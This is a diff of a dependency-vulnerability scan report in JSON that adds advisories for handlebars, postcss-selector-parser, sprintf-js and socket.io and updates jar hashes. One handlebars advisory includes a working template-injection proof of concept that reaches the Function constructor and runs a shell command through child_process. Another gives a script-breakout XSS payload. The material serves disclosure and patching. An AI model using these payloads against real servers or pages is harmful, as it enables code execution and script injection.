+                "description": "## Summary\n\nHandlebars can expose the `Function` constructor despite its prototype-access deny list. When a template reaches `Function.prototype`, its own `constructor` property is returned before the deny list is checked. An attacker who can render a controlled template with `allowProtoMethodsByDefault: true` can inject and execute arbitrary JavaScript, leading to Remote Code Execution on the server.\n\n## Description\n\n`lookupProperty` trusts own properties:\n\n```js\nif (Object.prototype.hasOwnProperty.call(parent, propertyName)) {\n  return result;\n}\n```\n\nNormally, prototype-derived values reach `resultIsAllowed`, which blocks dangerous method names such as `constructor`. However, `constructor` is itself an own property of prototype objects:\n\n```js\nFunction.prototype.constructor === Function;\nString.prototype.constructor === String;\nObject.prototype.constructor === Object;\n```\n\nAs a result, once a template reaches `Function.prototype`, looking up `constructor` returns `Function` without consulting the deny list.\n\n## Proof of Concept\n\nAn attacker needs to reach any prototype object where constructor is an own property, then access constructor to obtain Function. The shortest path requires only an accessible function in the template context:\n\n1. Access a function's prototype: {{lookup myFunction \"proto\"}} resolves to Function.prototype. The proto property is not in the deny list and is permitted when allowProtoMethodsByDefault is true (since the result is a function).\n2. Access constructor via own property bypass: {{lookup (lookup myFunction \"\\_\\_proto__\") \"constructor\"}} resolves to Function. Because Function.prototype.constructor is an own property of Function.prototype, hasOwnProperty returns true and lookupProperty returns the value without calling resultIsAllowed. The deny list entry constructor: false is never evaluated.\n3. Construct and execute arbitrary code: The attacker uses Function to create a function with attacker-controlled body content and triggers its execution through Handlebars' template rendering mechanics (e.g., #with calling functions, lambda processing, or #each iteration combined with apply).\n\n```javascript\nconst Handlebars = require('handlebars');\n\n\/\/ constructor deny list bypass via hasOwnProperty check in lookupProperty\nconst template = Handlebars.compile(\n    \/\/ construct code array from template string literal\n    '{{#with a}}' +\n      '{{lookup \"\" (push \"return process.mainModule.require(\\'child_process\\').execSync(\\'id\\').toString()\")}}' +\n      '{{lookup \"\" (pop)}}' +\n      '{{lookup \"\" (shift)}}' +\n    '{{\/with}}' +\n\n    \/\/ access Function via own property bypass on Function.prototype.constructor\n    '{{lookup \"\" (@root.a.push (lookup (lookup fn \"__proto__\") \"constructor\"))}}' +\n\n    \/\/ #each sets depth0=Function without calling it, apply avoids hash body\n    '{{#each @root}}{{#if @index}}{{else}}' +\n      '{{#with (this.apply null @root.a)}}{{this}}{{\/with}}' +\n    '{{\/if}}{{\/each}}'\n);\n\nconst result = template(\n    { fn: function(){}, a: [0] },\n    { allowProtoMethodsByDefault: true }\n);\n\nconsole.log(result.trim());\n\n\/\/ output: uid=1000(node) gid=1000(node) groups=1000(node)\n```\n\n## Workarounds\n\nDo not set `allowProtoMethodsByDefault: true` when compiling untrusted templates with untrusted data.",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-106445","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-106445"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/pull\/2185","name": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/pull\/2185"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/releases\/tag\/v4.7.10","name": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/releases\/tag\/v4.7.10"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/commit\/ceec388abe1d1aac8f6369860d5f390fa71ef4fa","name": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/commit\/ceec388abe1d1aac8f6369860d5f390fa71ef4fa"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/security\/advisories\/GHSA-p8wg-vrv2-v86f","name": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/security\/advisories\/GHSA-p8wg-vrv2-v86f"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-p8wg-vrv2-v86f","name": "https:\/\/github.com\/advisories\/GHSA-p8wg-vrv2-v86f"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:handlebars:\\>\\=4.0.0\\<\\=4.7.9:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }, {
@@ -5397,6 +5631,46 @@
  {
                         "software": { 
                             "id":"cpe:2.3:a:*:handlebars:\\>\\=4.0.0\\<4.7.9:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }, {
+                "source": "NPM",
+                "name": "GHSA-xw65-4hp5-5hc7",
+"unscored": "true", "severity" : "moderate",
+                    "cvssv3": {
+                        "baseScore": 4.699999809265137
+                        ,"attackVector": "NETWORK"
+                        ,"attackComplexity": "HIGH"
+                        ,"privilegesRequired": "NONE"
+                        ,"userInteraction": "REQUIRED"
+                        ,"scope": "CHANGED"
+                        ,"confidentialityImpact": "LOW"
+                        ,"integrityImpact": "LOW"
+                        ,"availabilityImpact": "NONE"
+                        ,"baseSeverity": "MEDIUM"
+,"version": "3.1"                    },
+                    "cwes": [
+                        "CWE-116"                    ],
+                "description": "## Summary\n\n`Handlebars.precompile()` generates JavaScript source that is commonly embedded in browser `<script>` elements. Before the fix, static template text containing `<\/script>` was emitted unchanged. HTML parsers recognize `<\/script>` even inside a JavaScript string literal, closing the surrounding script element and allowing following attacker-controlled markup to be parsed and executed.\n\nThis affects applications that precompile attacker-controlled templates and embed the generated source directly in an HTML `<script>` element. It does not affect ordinary server-side rendering or precompiled templates delivered as external JavaScript files.\n\n## Details\n\nStatic text is serialized by `quotedString()` in `lib\/handlebars\/compiler\/code-gen.js`. The generated JavaScript is valid, but JavaScript quoting alone does not make it safe to embed in HTML. In HTML script data, the sequence `<\/script>` terminates the element regardless of JavaScript string context.\n\nOn affected releases, this template:\n\n```handlebars\nsafe<\/script><script>alert(\"XSS\")<\/script><script>\n```\n\ncould produce generated source containing:\n\n```js\nreturn 'safe<\/script><script>alert(\"XSS\")<\/script><script>';\n```\n\nWhen included inline in an HTML document, the first `<\/script>` closes the script containing the precompiled template. The next `<script>` element is then parsed as HTML and executes.\n\n## Proof of Concept\n\n```js\nconst Handlebars = require('handlebars');\n\nconst template = 'safe<\/script><script>alert(\"XSS\")<\/script><script>';\nconst output = Handlebars.precompile(template);\n\nconsole.log(output.includes('<\/script>'));\n```\n\nAffected versions print `true`. Embedding `output` directly in an inline `<script>` element allows the injected script tag to be parsed by the browser.\n\n## Workarounds\n\n- Do not inline precompiled output from untrusted templates into HTML documents.\n- Serve generated precompiled templates as external JavaScript files where practical.\n\n## Credits\n\nReported by Curly-Haired-Baboon Aka Laplas",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-106444","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-106444"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/pull\/2185","name": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/pull\/2185"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/releases\/tag\/v4.7.10","name": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/releases\/tag\/v4.7.10"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/security\/advisories\/GHSA-xw65-4hp5-5hc7","name": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/security\/advisories\/GHSA-xw65-4hp5-5hc7"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-xw65-4hp5-5hc7","name": "https:\/\/github.com\/advisories\/GHSA-xw65-4hp5-5hc7"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/commit\/609d1b11c833c9a3e00f56f2f34d22f425446725","name": "https:\/\/github.com\/handlebars-lang\/handlebars.js\/commit\/609d1b11c833c9a3e00f56f2f34d22f425446725"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:handlebars:\\>\\=4.0.0\\<\\=4.7.9:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }, {
@@ -6395,9 +6669,9 @@
             "isVirtual": false,
             "fileName": "idgen-6.0.0-SNAPSHOT-javadoc.jar",
             "filePath": "\/github\/workspace\/omod\/target\/idgen-6.0.0-SNAPSHOT-javadoc.jar"
-,"md5": "0dc0c49637b9970d387f2aaa80c1fa69",
-            "sha1": "bbf72ce9314e7eb3f5f2ecdb3e23bbc952b4f34b",
-            "sha256": "3653fbbb8ecf1f705e32aa5c4995df69c63916b91aa66d901d2ff907724682a6"            ,"evidenceCollected": {
+,"md5": "16cce463207923479428158061f14990",
+            "sha1": "3a852ef8359640531e8d2cde3ce06c587bb95a84",
+            "sha256": "2e6700d042f330bc26b478c5939b8b7ec2ff048eef85f7756f92fda04cad222d"            ,"evidenceCollected": {
                 "vendorEvidence": [
 {
                             "type": "vendor",
@@ -6438,9 +6712,9 @@
             "isVirtual": false,
             "fileName": "idgen-6.0.0-SNAPSHOT-sources.jar",
             "filePath": "\/github\/workspace\/omod\/target\/idgen-6.0.0-SNAPSHOT-sources.jar"
-,"md5": "6321272563500ad9f48b5a38a06248a7",
-            "sha1": "75369998824e532b455f20757dc1bd631e76cd78",
-            "sha256": "4e0997c254e0db5c9568f2ababc6c01a7908acc054bc0b24bec4cf9dae5c6ebe"            ,"evidenceCollected": {
+,"md5": "2650713f0a55a751a7550e067550e73b",
+            "sha1": "78e5b61ba72f4e1411f9959acaf9b8ee09fa5e22",
+            "sha256": "bc7dcdd8d63e2ea0b80f41003eba75d6e4616c583808f215691a689a1bc002cb"            ,"evidenceCollected": {
                 "vendorEvidence": [
 {
                             "type": "vendor",
@@ -6582,9 +6856,9 @@
             "isVirtual": false,
             "fileName": "idgen-6.0.0-SNAPSHOT-tests.jar",
             "filePath": "\/github\/workspace\/omod\/target\/idgen-6.0.0-SNAPSHOT-tests.jar"
-,"md5": "be6f68b424c258ae4bb8b9fe8f6e036c",
-            "sha1": "96f18078ba4a48461198bb0e584387d328d1359d",
-            "sha256": "f07de434eabf0a0a343ed5214fb0cc7267d78d424f8a5e15ea4b8b707d9f685d"            ,"evidenceCollected": {
+,"md5": "97ce049bc9f25cd31b7b728f897d79e8",
+            "sha1": "23a76e9985eb97768b9582aaf2f3b64fdd6b2642",
+            "sha256": "82769f3d99c3ccb9c010a7a704ef911a167d35c440f8a3cc388bbc6c5d745096"            ,"evidenceCollected": {
                 "vendorEvidence": [
 {
                             "type": "vendor",
@@ -6695,9 +6969,9 @@
             "isVirtual": false,
             "fileName": "idgen-6.0.0-SNAPSHOT.jar",
             "filePath": "\/github\/workspace\/omod\/target\/idgen-6.0.0-SNAPSHOT.jar"
-,"md5": "e4945110c4964ddcdb8cfaea3430694d",
-            "sha1": "9b58245122f01c2244e3c7028797ec40d31f636c",
-            "sha256": "07b5e61744e054fcf7f95e1e8b3022afb51806b51f8fd6aa4aac03b4956fcbde"            ,"evidenceCollected": {
+,"md5": "ecc5a5b8b9d8bc189dbab6c3366f9e2b",
+            "sha1": "562b6b50f008d7ff164e10c74112b55e6e63b453",
+            "sha256": "064e8702efb090cd98dc6bd95b175d1ca4cc49ddd458ddb39b00daf2e81206f0"            ,"evidenceCollected": {
                 "vendorEvidence": [
 {
                             "type": "vendor",
@@ -6808,9 +7082,9 @@
             "isVirtual": false,
             "fileName": "idgen-api-6.0.0-SNAPSHOT-javadoc.jar",
             "filePath": "\/github\/workspace\/api\/target\/idgen-api-6.0.0-SNAPSHOT-javadoc.jar"
-,"md5": "c25f364cc8c05d9bd126bfcd71f6165f",
-            "sha1": "c896480404a62ae2c205a81e711b69fd3cdee8a4",
-            "sha256": "e0b47a4a449d142504e133e39fba970a3205b682a456ca1c44f10c9d94b10556"            ,"evidenceCollected": {
+,"md5": "7916bd0e3bb4a44d21727f989c3a2837",
+            "sha1": "02826f346cc7e72819737549da0b5c88a3222fab",
+            "sha256": "8b36e7ecdb65e83dbcab68fa8c646fc522e1eac29b343dca95e879e6e11249a1"            ,"evidenceCollected": {
                 "vendorEvidence": [
 {
                             "type": "vendor",
@@ -6892,9 +7166,9 @@
             "isVirtual": false,
             "fileName": "idgen-api-6.0.0-SNAPSHOT-sources.jar",
             "filePath": "\/github\/workspace\/api\/target\/idgen-api-6.0.0-SNAPSHOT-sources.jar"
-,"md5": "ac0d83c476bd7a213070bb216e20c225",
-            "sha1": "ac1dd01e3b2a688d55632cfdea097a12e7f3e83c",
-            "sha256": "4b0b57be2efa143189223ed4bbaf750d141ac010c0cbdf4b637c2a81d0949527"            ,"evidenceCollected": {
+,"md5": "3397dd03be15c387be2e5fc7cbd1d9a3",
+            "sha1": "0aaa768cca0a437fcecd07989d0383f9f2397960",
+            "sha256": "de057a2bae44ba9387aca82dee1b3f77f702e359197603f34381c6683fe4216b"            ,"evidenceCollected": {
                 "vendorEvidence": [
 {
                             "type": "vendor",
@@ -6935,16 +7209,16 @@
             "isVirtual": false,
             "fileName": "idgen-api-6.0.0-SNAPSHOT.jar",
             "filePath": "\/github\/workspace\/api\/target\/idgen-api-6.0.0-SNAPSHOT.jar"
-,"md5": "bb35dd2164fc81ee6b5b577043b25523",
-            "sha1": "a8ee8531ee71b88e5d81656c833615cbf6d54b41",
-            "sha256": "253f59dbf73132efed3b0d683f02a4754a8417daa36414364ca96d82b8cb1fe6","description": "API project for ID Generation"            ,"relatedDependencies": [
+,"md5": "5dc081f04fc3af9da360baedfd4f1763",
+            "sha1": "acdff519891388e4e5275bd4409ad6c4029348dd",
+            "sha256": "2ba0ae2c0bee3269dadbc11a2ea0b4c002882c7b037b253a1cb1e56a522b21ed","description": "API project for ID Generation"            ,"relatedDependencies": [
   {
                     "isVirtual": false,
                     "fileName": "idgen-api-6.0.0-SNAPSHOT-tests.jar",
                     "filePath": "\/github\/workspace\/api\/target\/idgen-api-6.0.0-SNAPSHOT-tests.jar"
-,"sha256": "c8fafb4d1e3f96df472f668e0870fe71ceefecd619aaa9c28dad293704430e1b",
-                    "sha1": "99431366584b94d8160fc8a21118af186452cd21",
-                    "md5": "fa2e79de963b6fb9bc448b02b2b2625e",
+,"sha256": "3fc71d8fdfd32adad1ce05359540d05abf978c2e1d97c2f93af36e1786224d15",
+                    "sha1": "75eb78d7ada3860086f5e1597d7c7ba69efd8a60",
+                    "md5": "3a5865420c7750bcb07fbdf6e0aef195",
                     "packageIds": [
                             {
                                 "id": "pkg:maven/org.openmrs.module/idgen-api@6.0.0-SNAPSHOT"
@@ -6955,9 +7229,9 @@
                     "isVirtual": false,
                     "fileName": "idgen-api-6.0.0-SNAPSHOT.jar",
                     "filePath": "\/github\/workspace\/omod\/target\/idgen-6.0.0-SNAPSHOT\/lib\/idgen-api-6.0.0-SNAPSHOT.jar"
-,"sha256": "253f59dbf73132efed3b0d683f02a4754a8417daa36414364ca96d82b8cb1fe6",
-                    "sha1": "a8ee8531ee71b88e5d81656c833615cbf6d54b41",
-                    "md5": "bb35dd2164fc81ee6b5b577043b25523"
+,"sha256": "2ba0ae2c0bee3269dadbc11a2ea0b4c002882c7b037b253a1cb1e56a522b21ed",
+                    "sha1": "acdff519891388e4e5275bd4409ad6c4029348dd",
+                    "md5": "5dc081f04fc3af9da360baedfd4f1763"
                 }
             ]
             ,"evidenceCollected": {
@@ -7223,6 +7497,8 @@
                 "references": [
  {
                         "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v3.8.4","name": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v3.8.4"                    }, {
+                        "source": "NPM Advisory reference: "
 ,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/a1a1ee412dcaa380ab325196283d06594ffe4b84","name": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/a1a1ee412dcaa380ab325196283d06594ffe4b84"                    }, {
                         "source": "NPM Advisory reference: "
 ,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v5.1.8","name": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v5.1.8"                    }, {
@@ -7239,7 +7515,7 @@
                 "vulnerableSoftware": [
  {
                         "software": { 
-                            "id":"cpe:2.3:a:*:immutable:\\<4.3.9:*:*:*:*:*:*:*"
+                            "id":"cpe:2.3:a:*:immutable:\\<3.8.4:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }, {
@@ -13365,6 +13641,86 @@
                     }                ]
                 }            ]        },{
             "isVirtual": true,
+            "fileName": "postcss-selector-parser:2.2.3",
+            "filePath": "\/github\/workspace\/owa\/package-lock.json?postcss-selector-parser"
+            ,"projectReferences": [
+                "package-lock.json: transitive"
+            ]
+            ,"evidenceCollected": {
+                "vendorEvidence": [
+{
+                            "type": "vendor",
+                            "confidence": "HIGH",
+                            "source": "package.json",
+                            "name": "name",
+                            "value": "postcss-selector-parser"
+                        }
+                ],
+                "productEvidence": [
+{
+                            "type": "product",
+                            "confidence": "HIGHEST",
+                            "source": "package.json",
+                            "name": "name",
+                            "value": "postcss-selector-parser"
+                    }
+                ],
+                "versionEvidence": [
+                    {
+                        "type": "version",
+                        "confidence": "HIGHEST",
+                        "source": "package.json",
+                        "name": "version",
+                        "value": "2.2.3"
+                    }
+                ]
+            }
+                ,"packages": [
+                    {
+                        "id": "pkg:npm\/postcss-selector-parser@2.2.3"
+,"confidence": "HIGHEST"                    }
+            ]
+            ,"vulnerabilities": [
+ {
+                "source": "NPM",
+                "name": "GHSA-rj75-hqrm-r3gf",
+"unscored": "true", "severity" : "moderate",
+                    "cvssv3": {
+                        "baseScore": 5.900000095367432
+                        ,"attackVector": "NETWORK"
+                        ,"attackComplexity": "HIGH"
+                        ,"privilegesRequired": "NONE"
+                        ,"userInteraction": "NONE"
+                        ,"scope": "UNCHANGED"
+                        ,"confidentialityImpact": "NONE"
+                        ,"integrityImpact": "NONE"
+                        ,"availabilityImpact": "HIGH"
+                        ,"baseSeverity": "MEDIUM"
+,"version": "3.1"                    },
+                    "cwes": [
+                        "CWE-400",                        "CWE-407"                    ],
+                "description": "### Impact\n\n`.` and `#` are not word delimiters in the tokenizer, so a flat selector such as\n`.a.a.a...` reaches `splitWord()` as a single word token carrying n class or id\nindexes. Three passes scanned those index arrays linearly for every index,\nmaking the parse O(n^2) in the number of indexes rather than in input length:\n`uniqs()`, the `indices.forEach` loop, and the Sass-interpolation filter.\nParsing a 400 KB flat selector took ~34 s on a modern laptop, fully occupying a\nsingle thread. A benign selector of identical byte size parses in tens of\nmilliseconds, so the cost is driven by the index count, not the input size.\nThe nesting depth of such a selector is 0, so the `maxNestingDepth` guard added\nin 7.1.3 offers no protection.\n\nReachability is deployment dependent. Only consumers that parse untrusted,\nattacker-supplied selectors synchronously in a request path are exposed, for\nexample CSS sanitizers, CSS-in-JS services and online playgrounds. Ordinary\nbuild-time use on trusted sources is not affected.\n\n### Patches\n\nFixed in 7.1.6. The three passes now use Set membership tests, making parsing\nlinear in the number of indexes. There is no behaviour change: parsing is\nbyte-identical on a differential corpus of 8413 selectors.\n\n### Workarounds\n\nCap the size of selectors accepted from untrusted sources before parsing.",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/postcss\/postcss-selector-parser\/releases\/tag\/7.1.6","name": "https:\/\/github.com\/postcss\/postcss-selector-parser\/releases\/tag\/7.1.6"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/postcss\/postcss-selector-parser\/commit\/62b191792df0a0bc56062e5a875bc74aae2a51cd","name": "https:\/\/github.com\/postcss\/postcss-selector-parser\/commit\/62b191792df0a0bc56062e5a875bc74aae2a51cd"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-rj75-hqrm-r3gf","name": "https:\/\/github.com\/advisories\/GHSA-rj75-hqrm-r3gf"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-104844","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-104844"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/postcss\/postcss-selector-parser\/security\/advisories\/GHSA-rj75-hqrm-r3gf","name": "https:\/\/github.com\/postcss\/postcss-selector-parser\/security\/advisories\/GHSA-rj75-hqrm-r3gf"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:postcss-selector-parser:\\<7.1.6:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }            ]        },{
+            "isVirtual": true,
             "fileName": "postcss:6.0.11",
             "filePath": "\/github\/workspace\/owa\/package-lock.json?postcss"
             ,"projectReferences": [
@@ -15060,7 +15416,7 @@
 ,"version": "3.1"                    },
                     "cwes": [
                         "CWE-754",                        "CWE-20"                    ],
-                "description": "### Impact\n\nA specially crafted Socket.IO packet can trigger an uncaught exception on the Socket.IO server, thus killing the Node.js process.\n\n```\nnode:events:502\n    throw err; \/\/ Unhandled 'error' event\n    ^\n\nError [ERR_UNHANDLED_ERROR]: Unhandled error. (undefined)\n    at new NodeError (node:internal\/errors:405:5)\n    at Socket.emit (node:events:500:17)\n    at \/myapp\/node_modules\/socket.io\/lib\/socket.js:531:14\n    at process.processTicksAndRejections (node:internal\/process\/task_queues:77:11) {\n  code: 'ERR_UNHANDLED_ERROR',\n  context: undefined\n}\n```\n\n### Affected versions\n\n| Version range    | Needs minor update?                            |\n|------------------|------------------------------------------------|\n| `4.6.2...latest` | Nothing to do               |\n| `3.0.0...4.6.1`  | Please upgrade to `socket.io@4.6.2` (at least) |\n| `2.3.0...2.5.0`  | Please upgrade to `socket.io@2.5.1`            |\n\n### Patches\n\nThis issue is fixed by https:\/\/github.com\/socketio\/socket.io\/commit\/15af22fc22bc6030fcead322c106f07640336115, included in `socket.io@4.6.2` (released in May 2023).\n\nThe fix was backported in the 2.x branch today: https:\/\/github.com\/socketio\/socket.io\/commit\/d30630ba10562bf987f4d2b42440fc41a828119c\n\n### Workarounds\n\nAs a workaround for the affected versions of the `socket.io` package, you can attach a listener for the \"error\" event:\n\n```js\nio.on(\"connection\", (socket) => {\n  socket.on(\"error\", () => {\n    \/\/ ...\n  });\n});\n```\n\n### For more information\n\nIf you have any questions or comments about this advisory:\n\n- Open a discussion [here](https:\/\/github.com\/socketio\/socket.io\/discussions)\n\nThanks a lot to [Paul Taylor](https:\/\/github.com\/Y0ursTruly) for the responsible disclosure.\n\n### References\n\n- https:\/\/github.com\/socketio\/socket.io\/commit\/15af22fc22bc6030fcead322c106f07640336115\n- https:\/\/github.com\/socketio\/socket.io\/commit\/d30630ba10562bf987f4d2b42440fc41a828119c\n",
+                "description": "### Impact\n\nA specially crafted Socket.IO packet can trigger an uncaught exception on the Socket.IO server, thus killing the Node.js process.\n\n```\nnode:events:502\n    throw err; \/\/ Unhandled 'error' event\n    ^\n\nError [ERR_UNHANDLED_ERROR]: Unhandled error. (undefined)\n    at new NodeError (node:internal\/errors:405:5)\n    at Socket.emit (node:events:500:17)\n    at \/myapp\/node_modules\/socket.io\/lib\/socket.js:531:14\n    at process.processTicksAndRejections (node:internal\/process\/task_queues:77:11) {\n  code: 'ERR_UNHANDLED_ERROR',\n  context: undefined\n}\n```\n\n### Affected versions\n\n| Version range    | Needs minor update?                            |\n|------------------|------------------------------------------------|\n| `4.6.2...latest` | Nothing to do               |\n| `3.0.0...4.6.1`  | Please upgrade to `socket.io@4.6.2` (at least) |\n| `2.3.0...2.5.0`  | Please upgrade to `socket.io@2.5.1`            |\n\n### Patches\n\nThis issue is fixed by https:\/\/github.com\/socketio\/socket.io\/commit\/15af22fc22bc6030fcead322c106f07640336115, included in `socket.io@4.6.2` (released in May 2023).\n\nThe fix was backported in the 2.x branch today: https:\/\/github.com\/socketio\/socket.io\/commit\/d30630ba10562bf987f4d2b42440fc41a828119c\n\n### Workarounds\n\nAs a workaround for the affected versions of the `socket.io` package, you can attach a listener for the \"error\" event:\n\n```js\nio.on(\"connection\", (socket) => {\n  socket.on(\"error\", () => {\n    \/\/ ...\n  });\n});\n```\n\n### For more information\n\nIf you have any questions or comments about this advisory:\n\n- Open a discussion [here](https:\/\/github.com\/socketio\/socket.io\/discussions)\n\nThanks a lot to [Paul Taylor](https:\/\/github.com\/Y0ursTruly) for the responsible disclosure.\n\n### References\n\n- https:\/\/github.com\/socketio\/socket.io\/commit\/15af22fc22bc6030fcead322c106f07640336115\n- https:\/\/github.com\/socketio\/socket.io\/commit\/d30630ba10562bf987f4d2b42440fc41a828119c",
                 "notes": "",
                 "references": [
  {
@@ -15077,7 +15433,7 @@
                 "vulnerableSoftware": [
  {
                         "software": { 
-                            "id":"cpe:2.3:a:*:socket.io:\\<2.5.0:*:*:*:*:*:*:*"
+                            "id":"cpe:2.3:a:*:socket.io:\\<2.5.1:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }, {
@@ -15120,6 +15476,88 @@
  {
                         "software": { 
                             "id":"cpe:2.3:a:*:socket.io:\\<2.4.0:*:*:*:*:*:*:*"
+                        }
+                    }                ]
+                }            ]        },{
+            "isVirtual": true,
+            "fileName": "sprintf-js:1.0.3",
+            "filePath": "\/github\/workspace\/owa\/package-lock.json?sprintf-js"
+            ,"projectReferences": [
+                "package-lock.json: transitive"
+            ]
+            ,"evidenceCollected": {
+                "vendorEvidence": [
+{
+                            "type": "vendor",
+                            "confidence": "HIGH",
+                            "source": "package.json",
+                            "name": "name",
+                            "value": "sprintf-js"
+                        }
+                ],
+                "productEvidence": [
+{
+                            "type": "product",
+                            "confidence": "HIGHEST",
+                            "source": "package.json",
+                            "name": "name",
+                            "value": "sprintf-js"
+                    }
+                ],
+                "versionEvidence": [
+                    {
+                        "type": "version",
+                        "confidence": "HIGHEST",
+                        "source": "package.json",
+                        "name": "version",
+                        "value": "1.0.3"
+                    }
+                ]
+            }
+                ,"packages": [
+                    {
+                        "id": "pkg:npm\/sprintf-js@1.0.3"
+,"confidence": "HIGHEST"                    }
+            ]
+            ,"vulnerabilities": [
+ {
+                "source": "NPM",
+                "name": "GHSA-hp3w-g68c-fv3c",
+"unscored": "true", "severity" : "moderate",
+                    "cvssv3": {
+                        "baseScore": 5.300000190734863
+                        ,"attackVector": "NETWORK"
+                        ,"attackComplexity": "LOW"
+                        ,"privilegesRequired": "NONE"
+                        ,"userInteraction": "NONE"
+                        ,"scope": "UNCHANGED"
+                        ,"confidentialityImpact": "NONE"
+                        ,"integrityImpact": "NONE"
+                        ,"availabilityImpact": "LOW"
+                        ,"baseSeverity": "MEDIUM"
+,"version": "3.1"                    },
+                    "cwes": [
+                        "CWE-1284"                    ],
+                "description": "sprintf-js through 1.1.3 passes unbounded precision specifiers to toFixed, toExponential, and toPrecision methods without validation, causing uncaught RangeError exceptions. Attackers who control format strings can inject precision values exceeding ECMAScript limits to abort calling operations with minimal payload.",
+                "notes": "",
+                "references": [
+ {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-97058","name": "https:\/\/nvd.nist.gov\/vuln\/detail\/CVE-2026-97058"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/alexei\/sprintf.js\/blob\/3a0d8c26d291b5bd9f1974877ecc50739921d6f5\/src\/sprintf.js#L84-L90","name": "https:\/\/github.com\/alexei\/sprintf.js\/blob\/3a0d8c26d291b5bd9f1974877ecc50739921d6f5\/src\/sprintf.js#L84-L90"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/alexei\/sprintf.js\/issues\/237","name": "https:\/\/github.com\/alexei\/sprintf.js\/issues\/237"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/alexei\/sprintf.js\/blob\/3a0d8c26d291b5bd9f1974877ecc50739921d6f5\/src\/sprintf.js#L17","name": "https:\/\/github.com\/alexei\/sprintf.js\/blob\/3a0d8c26d291b5bd9f1974877ecc50739921d6f5\/src\/sprintf.js#L17"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/www.vulncheck.com\/advisories\/sprintf-js-through-1.1.3-denial-of-service-via-unbounded-precision","name": "https:\/\/www.vulncheck.com\/advisories\/sprintf-js-through-1.1.3-denial-of-service-via-unbounded-precision"                    }, {
+                        "source": "NPM Advisory reference: "
+,"url": "https:\/\/github.com\/advisories\/GHSA-hp3w-g68c-fv3c","name": "https:\/\/github.com\/advisories\/GHSA-hp3w-g68c-fv3c"                    }                ],
+                "vulnerableSoftware": [
+ {
+                        "software": { 
+                            "id":"cpe:2.3:a:*:sprintf-js:\\<\\=1.1.3:*:*:*:*:*:*:*"
                         }
                     }                ]
                 }            ]        },{
@@ -16906,6 +17344,56 @@
             ]
             ,"vulnerabilities": [
  {
+                "source": "NPM",
+                "name": "GHSA-g84c-rxfj-3j2c",
+"unscored": "true", "severity" : "high",
+                    "cvssv3": {
+                        "baseScore": 7.400000095367432
+                        ,"attackVector": "NETWORK"
+                        ,"attackComplexity": "LOW"
+                        ,"privilegesRequired": "NONE"
+                        ,"userInteraction": "REQUIRED"
+                        ,"scope": "CHANGED"
+                        ,"confidentialityImpact": "HIGH"
+                        ,"integrityImpact": "NONE"
+                        ,"availabilityImpact": "NONE"
+                        ,"baseSeverity": "HIGH"
+,"version": "3.1"                    },
+                    "cwes": [
